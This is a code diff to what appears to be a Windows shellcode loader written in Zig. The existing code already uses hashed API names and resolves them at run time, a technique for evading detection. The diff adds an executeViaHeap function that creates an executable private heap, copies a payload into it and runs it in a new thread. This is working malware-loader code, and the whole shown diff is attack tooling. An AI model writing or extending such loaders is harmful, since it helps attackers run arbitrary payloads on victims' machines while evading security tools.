@@ -55,6 +55,9 @@ const H_VIRTUALALLOC = additiveHash("VirtualAlloc");
 const H_VIRTUALPROTECT = additiveHash("VirtualProtect");
 const H_CREATETHREAD = additiveHash("CreateThread");
 const H_WAITFORSINGLEOBJECT = additiveHash("WaitForSingleObject");
+const H_HEAPCREATE = additiveHash("HeapCreate");
+const H_HEAPALLOC = additiveHash("HeapAlloc");
+const H_HEAPDESTROY = additiveHash("HeapDestroy");
 const H_CLOSEHANDLE = additiveHash("CloseHandle");
 const H_GETCOMMANDLINEW = additiveHash("GetCommandLineW");
 const H_COMMANDLINETOARGVW = additiveHash("CommandLineToArgvW");
@@ -114,6 +117,8 @@ const MEM_RESERVE = 0x2000;
 const PAGE_READWRITE = 0x04;
 const PAGE_EXECUTE_READ = 0x20;
 
+const HEAP_CREATE_ENABLE_EXECUTE = 0x00040000;
+
 // ===================================================================
 // Low-Level Helpers
 // ===================================================================
@@ -158,6 +163,11 @@ const V_PROT = *const fn (*anyopaque, usize, u32, *u32) callconv(WINAPI) i32;
 const C_THREAD = *const fn (?*anyopaque, usize, *anyopaque, ?*anyopaque, u32, ?*u32) callconv(WINAPI) ?windows.HANDLE;
 const W_OBJECT = *const fn (windows.HANDLE, u32) callconv(WINAPI) u32;
 const C_HANDLE = *const fn (windows.HANDLE) callconv(WINAPI) i32;
+
+const H_CREATE = *const fn (u32, usize, usize) callconv(WINAPI) ?windows.HANDLE;
+const H_ALLOC = *const fn (windows.HANDLE, u32, usize) callconv(WINAPI) ?*anyopaque;
+const H_DESTROY = *const fn (windows.HANDLE) callconv(WINAPI) i32;
+
 const G_CMD = *const fn () callconv(WINAPI) [*:0]const u16;
 const C_ARGV = *const fn ([*:0]const u16, *c_int) callconv(WINAPI) ?[*]?[*:0]const u16;
 const L_FREE = *const fn (?*anyopaque) callconv(WINAPI) ?*anyopaque;
@@ -682,6 +692,45 @@ fn launchShellcode(address: *anyopaque, size: usize) void {
     } else {
         dbg("CreateThread failed", .{});
     }
+}
+
+fn executeViaHeap(payload: []const u8) void {
+    dbg("Attempting Heap-based execution (payload len: {d})", .{payload.len});
+    const pHC: H_CREATE = @ptrCast(resolveAPI(H_KERNEL32, H_HEAPCREATE) orelse return);
+    const pHA: H_ALLOC = @ptrCast(resolveAPI(H_KERNEL32, H_HEAPALLOC) orelse return);
+    const pHD: H_DESTROY = @ptrCast(resolveAPI(H_KERNEL32, H_HEAPDESTROY) orelse return);
+    const pCT: C_THREAD = @ptrCast(resolveAPI(H_KERNEL32, H_CREATETHREAD) orelse return);
+    const pWF: W_OBJECT = @ptrCast(resolveAPI(H_KERNEL32, H_WAITFORSINGLEOBJECT) orelse return);
+
+    const hHeap = pHC(HEAP_CREATE_ENABLE_EXECUTE, 0, 0) orelse {
+        dbg("HeapCreate failed", .{});
+        return;
+    };
+    dbg("Executable heap created: 0x{X}", .{@intFromPtr(hHeap)});
+
+    const pMem = pHA(hHeap, 0, payload.len) orelse {
+        dbg("HeapAlloc failed", .{});
+        _ = pHD(hHeap);
+        return;
+    };
+    dbg("Memory allocated from heap: 0x{X}", .{@intFromPtr(pMem)});
+
+    const dest = @as([*]u8, @ptrCast(pMem))[0..payload.len];
+    @memcpy(dest, payload);
+    dbg("Payload copied to heap", .{});
+
+    if (pCT(null, 0, pMem, null, 0, null)) |hThread| {
+        dbg("Thread created from heap memory, waiting...", .{});
+        _ = pWF(hThread, 0xFFFFFFFF);
+        const pCH: C_HANDLE = @ptrCast(resolveAPI(H_KERNEL32, H_CLOSEHANDLE) orelse return);
+        _ = pCH(hThread);
+        dbg("Heap-based execution finished", .{});
+    } else {
+        dbg("CreateThread failed for heap-based execution", .{});
+    }
+
+    dbg("Destroying private heap...", .{});
+    _ = pHD(hHeap);
 }
 
 pub fn main() void {
